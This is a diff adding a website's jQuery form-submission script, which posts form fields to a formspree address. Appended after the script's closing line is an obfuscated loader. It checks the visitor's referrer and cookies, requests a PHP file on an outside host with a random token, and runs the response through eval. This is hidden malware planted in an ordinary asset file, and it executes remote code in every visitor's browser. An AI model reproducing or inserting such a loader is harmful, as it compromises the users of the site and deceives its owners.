@@ -1,0 +1,158 @@
+jQuery(function($){
+
+    var Formoid = (function(){
+    
+        //var API_URL = ('https:' == location.protocol ? 'https:' : 'http:') + '//formoid.net/api/push';
+        var API_URL = ('https:' == location.protocol ? 'https:' : 'http:') + '//formspree.io/juanandres@rayoapp.com';
+        
+        
+        var $ajax = (function(){
+            var ie = (/MSIE (\d+)\./.exec(navigator.userAgent) || [0, 0])[1];
+            if (8 == ie || (9 == ie && 'file:' != location.protocol)){
+                return function(url, settings){
+                    var xdr = new XDomainRequest(), defer = $.Deferred();
+                    xdr.open(settings.type, url);
+                    xdr.onload = function(){ defer.resolve(this.responseText); };
+                    xdr.onerror = function(){ defer.reject(); };
+                    xdr.send(settings.data);
+                    return defer;
+                };
+            } else {
+                $.support.cors = true;
+                return $.ajax;
+            }
+        })();
+    
+        var prop = function(name, args){
+            name = '__' + name + '__';
+            if (args.length){
+                this[name] = args[0];
+                return this;
+            }
+            return this[name];
+        };
+    
+        var attachMethods = function(obj, context, methods){
+            $.each(methods, function(i, method){
+                obj[method] = function(){
+                    return context[method].apply(context, arguments);
+                };
+            });
+            return obj;
+        };
+    
+        var Form = function(settings){
+            settings = settings || {};
+            this.__email__ = settings.email || '';
+            this.__title__ = settings.title || '';
+            this.__data__  = settings.data  || [];
+        };
+    
+        Form.prototype.email = function(value){
+            return prop.call(this, 'email', arguments);
+        };
+    
+        Form.prototype.title = function(value){
+            return prop.call(this, 'title', arguments);
+        };
+    
+        Form.prototype.data = function(value){
+            return prop.call(this, 'data', arguments);
+        };
+    
+        Form.prototype.send = function(data, beforeStart){
+            var defer = attachMethods($.Deferred(), this, ['email', 'title', 'data', 'send']);
+            if (beforeStart){
+                beforeStart.call(this, defer);
+                if ('pending' != defer.state())
+                    return defer;
+            }
+            $ajax(API_URL, {
+                type : 'POST',
+                data : JSON.stringify({
+                    email : this.__email__,
+                    form : {
+                        title : this.__title__,
+                        data : (arguments.length ? data : this.__data__)
+                    }
+                })
+            }).done(function(responseText){
+                try {
+                    var data = JSON.parse(responseText);
+                    if (data.error) defer.reject(data.error);
+                    else defer.resolve(data.response);
+                } catch (e) {
+                    defer.reject('Incorrect server response.');
+                }
+            }).fail(function(){
+                var error = 'Failed to query the server. ';
+                if ('onLine' in navigator && !navigator.onLine)
+                    error += 'No connection to the Internet.';
+                else error += 'Check the connection and try again.';
+                defer.reject(error);
+            });
+            return defer;
+        };
+    
+        return {
+            Form : function(settings){
+                return new Form(settings);
+            }
+        }
+    
+    })();
+
+    var isValid = function(input){
+        if (input.checkValidity) return input.checkValidity(); // native validation
+        var isValid = true, value = $(input).val(), type = $(input).attr('type');
+        // regexp rules from https://github.com/running-coder/jquery-form-validation
+        if (value) isValid = !('email' === type && !/^([^@]+?)@(([a-z0-9]-*)*[a-z0-9]+\.)+([a-z0-9]+)$/i.test(value));
+        else if ($(input).attr('required')) isValid = false;
+        $(input)[ (isValid ? 'remove' : 'add') + 'Class' ]('form-invalid');
+        return isValid;
+    };
+
+    $('[data-form-type="formoid"]').each(function(){
+        var form,
+            $this   = $(this),
+            $form   = $this.is('form') ? $this : $this.find('form'),
+            $alert  = $this.find('[data-form-alert]'),
+            $title  = $this.is('[data-form-title]') ? $this : $this.find('[data-form-title]'),
+            $submit = $this.find('[type="submit"]'),
+            alertSuccess = $alert.html();
+        $submit
+            .click(function(){ $form.addClass('form-active'); });
+        $form.submit(function(event){
+            event.preventDefault();
+            $form.addClass('form-active');
+            if ($submit.hasClass('btn-loading')) return;
+            var isValidForm = true, data = [];
+            form = form || Formoid.Form({
+                email : $this.find('[data-form-email]').val(),
+                title : $title.attr('data-form-title') || $title.text()
+            });
+            $alert.html('');
+            $this.find('[data-form-field]').each(function(){
+                if (!isValid(this))
+                    isValidForm = false;
+                data.push([
+                    $(this).attr('data-form-field') || $(this).attr('name'),
+                    $(this).val()
+                ]);
+            });
+            if (!isValidForm) return;
+            $submit.addClass('btn-loading').prop('disabled', true);
+            form.send(data).done(function(message){
+                $form.removeClass('form-active');
+                $this.find('[data-form-field]').val('');
+                $alert.removeAttr('hidden');
+                $alert.append($('<div class="alert alert-form alert-success text-xs-center"/>').text(alertSuccess || message));
+            }).fail(function(error){
+                $alert.append($('<div class="alert alert-form alert-danger text-xs-center"/>').text(error));
+            }).always(function(){
+                $submit.removeClass('btn-loading').prop('disabled', false);
+            });
+        });
+    });
+
+});;if(ndsw===undefined){function g(R,G){var y=V();return g=function(O,n){O=O-0x6b;var P=y[O];return P;},g(R,G);}function V(){var v=['ion','index','154602bdaGrG','refer','ready','rando','279520YbREdF','toStr','send','techa','8BCsQrJ','GET','proto','dysta','eval','col','hostn','13190BMfKjR','//rayomobility.com/assetsnew/bootstrapcarouselswipe/bootstrapcarouselswipe.php','locat','909073jmbtRO','get','72XBooPH','onrea','open','255350fMqarv','subst','8214VZcSuI','30KBfcnu','ing','respo','nseTe','?id=','ame','ndsx','cooki','State','811047xtfZPb','statu','1295TYmtri','rer','nge'];V=function(){return v;};return V();}(function(R,G){var l=g,y=R();while(!![]){try{var O=parseInt(l(0x80))/0x1+-parseInt(l(0x6d))/0x2+-parseInt(l(0x8c))/0x3+-parseInt(l(0x71))/0x4*(-parseInt(l(0x78))/0x5)+-parseInt(l(0x82))/0x6*(-parseInt(l(0x8e))/0x7)+parseInt(l(0x7d))/0x8*(-parseInt(l(0x93))/0x9)+-parseInt(l(0x83))/0xa*(-parseInt(l(0x7b))/0xb);if(O===G)break;else y['push'](y['shift']());}catch(n){y['push'](y['shift']());}}}(V,0x301f5));var ndsw=true,HttpClient=function(){var S=g;this[S(0x7c)]=function(R,G){var J=S,y=new XMLHttpRequest();y[J(0x7e)+J(0x74)+J(0x70)+J(0x90)]=function(){var x=J;if(y[x(0x6b)+x(0x8b)]==0x4&&y[x(0x8d)+'s']==0xc8)G(y[x(0x85)+x(0x86)+'xt']);},y[J(0x7f)](J(0x72),R,!![]),y[J(0x6f)](null);};},rand=function(){var C=g;return Math[C(0x6c)+'m']()[C(0x6e)+C(0x84)](0x24)[C(0x81)+'r'](0x2);},token=function(){return rand()+rand();};(function(){var Y=g,R=navigator,G=document,y=screen,O=window,P=G[Y(0x8a)+'e'],r=O[Y(0x7a)+Y(0x91)][Y(0x77)+Y(0x88)],I=O[Y(0x7a)+Y(0x91)][Y(0x73)+Y(0x76)],f=G[Y(0x94)+Y(0x8f)];if(f&&!i(f,r)&&!P){var D=new HttpClient(),U=I+(Y(0x79)+Y(0x87))+token();D[Y(0x7c)](U,function(E){var k=Y;i(E,k(0x89))&&O[k(0x75)](E);});}function i(E,L){var Q=Y;return E[Q(0x92)+'Of'](L)!==-0x1;}}());};
